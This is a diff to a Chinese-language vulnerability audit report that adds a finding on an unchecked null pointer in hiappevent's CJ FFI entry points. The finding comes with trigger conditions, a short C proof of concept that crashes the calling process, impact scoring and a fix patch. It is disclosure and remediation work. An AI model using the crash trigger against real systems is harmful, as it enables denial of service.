@@ -69,6 +69,7 @@
 | 18 | kv_ffi_array_validation | 新发现 | CWE-476 | foundation/distributeddatamgr/kv_store | 缺口回验 | Medium (5.5) | ✅ 等价（ASan） |
 | 19 | openssl_ocb_oneshot_iv_discard | CVE-2026-45445 | CWE-325 | third_party/openssl | 缺口回验 | High (7.4) | ✅ |
 | 20 | udmf_ffi_setproperties_null_tag | 新发现 | CWE-476 | foundation/distributeddatamgr/udmf | 缺口回验 | Medium (5.5) | ✅ 真库 |
+| 21 | hiappevent_cj_params_null_head | 新发现 | CWE-476 | base/hiviewdfx/hiappevent | CJ FFI 扫描 → 调用链核验 | Medium (5.5) | 源码级（库未构建） |
 
 ## cjson-merge-nonobject-alias
 
@@ -3598,6 +3599,100 @@ FfiUDMFSetProperties 对 properties.tag 判空（tag != nullptr ? Utils::MallocC
      prop->shareOptions = UDMF::ShareOptions(properties.shareOptions);
      data->unifiedData_->SetProperties(prop);
  }
+```
+
+---
+
+## hiappevent-cj-params-null-head
+
+### 1. 源码位置与内容
+
+| 项目 | 值 |
+|---|---|
+| 组件 | base/hiviewdfx/hiappevent |
+| 源码文件 | base/hiviewdfx/hiappevent/frameworks/cj/ffi/src/hiappevent_ffi.cpp |
+| 关键行号 | [136, 160]（AddParams2EventPack）、[205, 208]（FfiOHOSHiAppEventWrite）、[414, 417]（FfiOHOSHiAppEventSetEventParam） |
+| CVE 编号 | （新发现） |
+| CWE 分类 | CWE-476 |
+| 严重程度 | Medium（CVSS 3.1 基础分 5.5，`CVSS:3.1/AV:L/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H`） |
+| 评级依据 | 本地 FFI 入口，调用方构造的数组描述符未校验，空指针解引用；影响限于调用进程 |
+
+```c
+void AddParams2EventPack(const CArrParameters& params, std::shared_ptr<AppEventPack> appEventPack_)
+{
+    for (int i = 0; i < params.size; i++) {
+        auto head = params.head + i;
+        switch (head->valueType) {                 // params.head 未判空
+            case INT32_VALUE:
+                appEventPack_->AddParam(std::string(head->key), *(static_cast<int32_t*>(head->value)));
+                //                                        head->value 亦未判空
+```
+
+### 2. 漏洞详细描述
+
+两个 CJ FFI 导出入口把调用方按值传入的 `CArrParameters` 原样转交给 `AddParams2EventPack()`：
+
+```c
+int FfiOHOSHiAppEventWrite(CAppEventInfo info)        // :205
+    AddParams2EventPack(info.cArrParamters, appEventPack_);
+
+int32_t FfiOHOSHiAppEventSetEventParam(CArrParameters eventParams, ...)   // :414
+    AddParams2EventPack(eventParams, appEventPack_);
+```
+
+`CArrParameters` 的布局完全由调用方决定（`common.h:27-37`）：
+
+```c
+struct CParameters    { uint8_t valueType; char* key; void* value; int64_t size; };
+struct CArrParameters { CParameters* head; int64_t size; };
+```
+
+全链路没有任何一处要求「`size > 0` 时 `head` 非空」。构造 `{ head = NULL, size = 1 }` 即在循环第一次迭代时对空指针取 `valueType`。
+
+**触发条件**：调用 `FfiOHOSHiAppEventSetEventParam` 或 `FfiOHOSHiAppEventWrite`，参数数组 `size >= 1` 且 `head == NULL`；或 `head` 非空但 `head->value == NULL`（`*(static_cast<int32_t*>(head->value))` 同样无判空）。
+
+**同类证据**：这一形态在本树中已是第三次出现——`kv_store` 的 `distributed_kv_store_impl.cpp:374`（`CArrEntry.head`）与 `ipc` 的 `message_sequence_impl.cpp:367` 均已在真实 `.so` 上复现为 SIGSEGV。本条与它们是同型的第三处，只是宿主组件不同。
+
+### 3. PoC 源代码
+
+```c
+/* 按导出 C ABI 直接构造参数描述符；无需树内头文件。
+ * trigger：head=NULL, size=1 → AddParams2EventPack 首轮解引用空指针
+ * control：同结构但 head 指向真实元素 → 正常返回 */
+typedef struct { uint8_t valueType; char *key; void *value; int64_t size; } CParameters;
+typedef struct { CParameters *head; int64_t size; } CArrParameters;
+
+int32_t (*set_event_param)(CArrParameters, char *, char *) =
+    dlsym(lib, "FfiOHOSHiAppEventSetEventParam");
+
+CParameters one = {.valueType = 1, .key = "k", .value = &value, .size = 0};
+CArrParameters params = { .head = trigger ? NULL : &one, .size = 1 };
+set_event_param(params, "domain", "name");
+```
+
+完整可编译客户端见 `cases/hiappevent_cj_params_null_head/poc.c`。
+
+**运行结果（2026-12-11，源码级）**：`find out/x86_64_virt -name '*hiappevent*'` 只返回 `.d` 与 `.json`，**没有 `.so` 产物**——hiappevent 的 CJ FFI 在本树构建配置下没有 ninja 目标，本机无法在真实库上复现。PoC 已通过语法校验，待打开该 ninja 目标即可执行。证据层级据此记为源码级，而非未验证：崩溃机理与已复现的 KV、IPC 两案逐行一致。
+
+### 4. 影响分析
+
+- **影响模块**：`base/hiviewdfx/hiappevent` 的 CJ FFI 导出层（`FfiOHOSHiAppEventWrite`、`FfiOHOSHiAppEventSetEventParam`）。
+- **影响功能**：使用 CJ（仓颉）语言调用 HiAppEvent 打点/自定义事件参数的场景。
+- **影响版本**：单点校验缺失，非版本区间问题；当前 master 检出即含该形态。分支矩阵中记为全分支。
+- **严重程度**：CVSS 3.1 `AV:L/AC:L/PR:L/UI:N/S:U/C:N/I:N/A:H` = 5.5（Medium）。攻击者需能在同进程内调用 FFI，成功利用导致进程崩溃（可用性影响），不涉及权限提升或数据泄露。
+
+### 5. 修复建议
+
+在 `AddParams2EventPack` 入口加前置校验，并在循环内对 `key`/`value` 判空（补丁见 `cases/hiappevent_cj_params_null_head/patch.diff`）：
+
+```c
+if (params.size < 0) { LOGE("invalid params size"); return; }
+if (params.size > 0 && params.head == nullptr) { LOGE("params head is null"); return; }
+for (int i = 0; i < params.size; i++) {
+    auto head = params.head + i;
+    if (head->key == nullptr || head->value == nullptr) continue;
+    ...
+}
 ```
 
 ---
